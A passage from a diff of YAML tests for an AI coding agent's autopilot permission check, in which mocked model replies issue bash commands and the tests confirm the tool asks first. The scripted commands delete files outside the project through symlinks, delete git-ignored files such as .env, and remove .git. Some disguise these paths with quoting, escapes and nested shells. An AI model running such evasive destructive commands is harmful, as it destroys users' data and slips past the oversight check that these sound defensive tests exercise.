x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x[[:x' x || true" } } }, { tool_use: { name: bash, input: { command: "rm -f [a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a[a" } } }] } }
+            - { anthropic: { text: "verdicts for ${run.id}." } }
+        expect: { equal: { $.active: true } }
+        save: { mark: $.last_seq }
+      - id: run
+        do: zest.run
+        with: { command: clean-print, args: ["al90-${run.id}", "--autopilot", "Judge for ${run.id}"] }
+        expect:
+          equal: { $.exit_code: 3, $.stdout_text: "verdicts for ${run.id}.\n" }
+      - id: answers-told
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.count: 2, $.unmatched: 0 }
+          contains:
+            "$.entries[1].body.messages[2].content[0].content": ["autopilot asks: it runs a command Zest can't read: gcloud projects"]
+            "$.entries[1].body.messages[2].content[1].content": ["autopilot asks: it deletes the project's .git folder: ."]
+      - id: ran
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        expect:
+          absent:
+            - "$.entries[1].body.messages[2].content[2].is_error"
+            - "$.entries[1].body.messages[2].content[3].is_error"
+            - "$.entries[1].body.messages[2].content[4].is_error"
+      - id: kept-0
+        do: files.read
+        with: { root: hostile, path: "al90-${run.id}/proj/a.txt" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+      - id: kept-1
+        do: files.read
+        with: { root: hostile, path: "al90-${run.id}/proj/.git/HEAD" }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.exists: true }
+
+  - id: al-91-find-builds-paths-in-a-shell-string
+    name: "under --autopilot a path that a find's shell string builds from what it finds is judged as that shell reads it, with quotes around {} alone, spaces, backslashes, patterns and mv, and asks when it leads outside the project, to what git ignores or into .git, while a string that only reads such a path and removes another runs"
+    steps:
+      - id: repo-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al91-${run.id}/proj/.git/HEAD", "ref: refs/heads/main\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-1
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al91-${run.id}/proj/.git/objects/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-2
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al91-${run.id}/proj/.git/refs/keep", ""] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: repo-3
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al91-${run.id}/proj/.gitignore", ".env\ndata/\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-0
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al91-${run.id}/proj/app/a.txt", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-1
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al91-${run.id}/proj/app/b.txt", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-2
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al91-${run.id}/proj/app/c.txt", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-3
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al91-${run.id}/proj/data/d", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-4
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al91-${run.id}/proj/.env", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-5
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al91-${run.id}/elsewhere/f", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: file-6
+        do: zest.run
+        with: { command: fixture, args: ["write", "hostile/al91-${run.id}/elsewhere/sub/f", "kept\n"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: link-0
+        do: zest.run
+        with: { command: fixture, args: ["link", "hostile/al91-${run.id}/proj/app/out", "../../elsewhere"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: link-1
+        do: zest.run
+        with: { command: fixture, args: ["link", "hostile/al91-${run.id}/proj/app/sp ace", "../../elsewhere"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: link-2
+        do: zest.run
+        with: { command: fixture, args: ["link", "hostile/al91-${run.id}/proj/app/dl", "../data"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: link-3
+        do: zest.run
+        with: { command: fixture, args: ["link", "hostile/al91-${run.id}/proj/glink", ".git"] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: link-4
+        do: zest.run
+        with: { command: fixture, args: ["link", "hostile/al91-${run.id}/proj/here", "."] }
+        expect: { equal: { $.exit_code: 0 } }
+      - id: answer
+        do: anthropic.respond
+        as: answers
+        with:
+          route: messages
+          answers:
+            - { anthropic: { content: [{ tool_use: { name: bash, input: { command: "touch asked-1; find . -name app -exec sh -c 'rm -f \"{}\"/out/f' \\;" } } }, { tool_use: { name: bash, input: { command: "touch asked-2; find . -name app -exec sh -c \"rm -f '{}'/out/f\" \\;" } } }, { tool_use: { name: bash, input: { command: "touch asked-3; find . -name app -exec sh -c 'rm -rf \"{}/sp ace/sub\"' \\;" } } }, { tool_use: { name: bash, input: { command: "touch asked-4; find . -name app -exec sh -c 'rm -f \"{}\"/dl/d' \\;" } } }, { tool_use: { name: bash, input: { command: "touch asked-5; find . -name here -exec sh -c 'rm -f \"{}\"/.env' \\;" } } }, { tool_use: { name: bash, input: { command: "touch asked-6; find . -name glink -exec sh -c 'rm -f \"{}\"/config' \\;" } } }, { tool_use: { name: bash, input: { command: "touch asked-7; find . -name app -exec sh -c 'mv {}/out/f moved' \\;" } } }, { tool_use: { name: bash, input: { command: "touch asked-8; find . -name app -exec sh -c 'rm -f {}/ou?/f' \\;" } } }, { tool_use: { name: bash, input: { command: "touch asked-9; find . -name app -exec sh -c 'rm -f {}/o\\ut/f' \\;" } } }, { tool_use: { name: bash, input: { command: "touch asked-10; find . -name app -exec sh -c 'cd / ; bash -c \"rm -f {}/out/f\"' \\;" } } }, { tool_use: { name: bash, input: { command: "test -z \"$(ls | grep ^asked-)\"" } } }, { tool_use: { name: bash, input: { command: "find . -name app -exec sh -c 'cp {}/out/f {}/f && rm {}/f' \\;" } } }, { tool_use: { name: bash, input: { command: "find . -name app -exec sh -c 'test -e {}/none/f || rm -f {}/a.txt' \\;" } } }, { tool_use: { name: bash, input: { command: "find . -name app -exec sh -c 'rm -f {}/b.txt; echo done {}/../x' \\;" } } }, { tool_use: { name: bash, input: { command: "find . -name app -exec sh -c 'mv \"{}\"/c.txt \"{}/d e.txt\"' \\;" } } }, { tool_use: { name: bash, input: { command: "test ! -e app/f && test ! -e app/a.txt && test ! -e app/b.txt && test -e \"app/d e.txt\"" } } }] } }
+            - { anthropic: { text: "verdicts for ${run.id}." } }
+        expect: { equal: { $.active: true } }
+        save: { mark: $.last_seq }
+      - id: run
+        do: zest.run
+        with: { command: clean-print, args: ["al91-${run.id}", "--autopilot", "Judge for ${run.id}"] }
+        expect:
+          equal: { $.exit_code: 3, $.stdout_text: "verdicts for ${run.id}.\n" }
+      - id: answers-told
+        do: anthropic.received
+        with: { after: "${mark}", where: { $.route: messages } }
+        eventually: { within: 20s, every: 200ms }
+        expect:
+          equal: { $.count: 2, $.unmatched: 0 }
+          contains:
+            "$.entries[1].body.messages[2].content[0].content": ["autopilot asks: it deletes outside the project: app/out/f"]
+            "$.entries[1].body.messages[2].content[1].content": ["autopilot asks: it deletes outside the project: app/out/f"]
+            "$.entries[1].body.messages[2].content[2].content": ["autopilot asks: it deletes outside the project: app/sp ace/sub"]
+            "$.entries[1].body.messages[2].content[3].content": ["autopilot asks: it deletes what git ignores, which /undo can't bring back: app/dl/d"]
+            "$.entries[1].body.messages[2].content[4].content": ["autopilot asks: it deletes what git ignores, which /undo can't bring back: here/.env"]
